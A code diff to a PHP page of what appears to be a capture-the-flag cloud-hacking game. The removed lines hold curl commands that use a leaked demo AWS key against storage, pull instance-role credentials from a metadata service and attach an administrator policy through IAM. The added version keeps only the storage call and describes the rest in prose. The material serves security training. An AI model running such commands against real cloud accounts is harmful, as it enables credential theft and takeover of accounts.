@@ -34,10 +34,9 @@ require_once __DIR__ . '/includes/header.php'; ?>
   <h3 style="margin-top:0">Reaching the cloud</h3>
   <p style="line-height:1.6;color:#8aa0b4">Use the AWS access key the Stage 2 <b>secrets</b> service leaked
      (<code>AKIAKESTRELDEMO0001</code>). Reach the cloud services from your foothold and pass your player key.</p>
-  <pre style="background:#0c131b;color:#d6e6f2;padding:14px;border-radius:6px;overflow:auto"># from your shell on the portal host:
-curl -H "X-Player-Key: <?= htmlspecialchars($P['player_key']) ?>" -H "X-AWS-Key: AKIAKESTRELDEMO0001" http://s3/
-curl -H "X-Player-Key: <?= htmlspecialchars($P['player_key']) ?>" http://metadata/latest/meta-data/iam/security-credentials/kestrel-ec2-role
-curl -H "X-Player-Key: <?= htmlspecialchars($P['player_key']) ?>" "http://iam/?awskey=AKIAKESTRELDEMO0001&action=AttachUserPolicy&policy=AdministratorAccess"</pre>
+  <pre style="background:#0c131b;color:#d6e6f2;padding:14px;border-radius:6px;overflow:auto"># reach the cloud services from your shell, authenticating with the leaked AWS key:
+curl -H "X-Player-Key: <?= htmlspecialchars($P['player_key']) ?>" -H "X-AWS-Key: AKIAKESTRELDEMO0001" http://s3/</pre>
+  <p style="line-height:1.6;color:#8aa0b4;margin-top:12px">Three cloud services: <b>s3</b> (object storage), <b>metadata</b> (instance metadata), <b>iam</b>. Loot storage, steal the instance role from the metadata service, then escalate IAM to administrator. Work out the exact metadata path and the privesc action yourself, or buy a hint.</p>
 </div>
 
 <div class="panel">
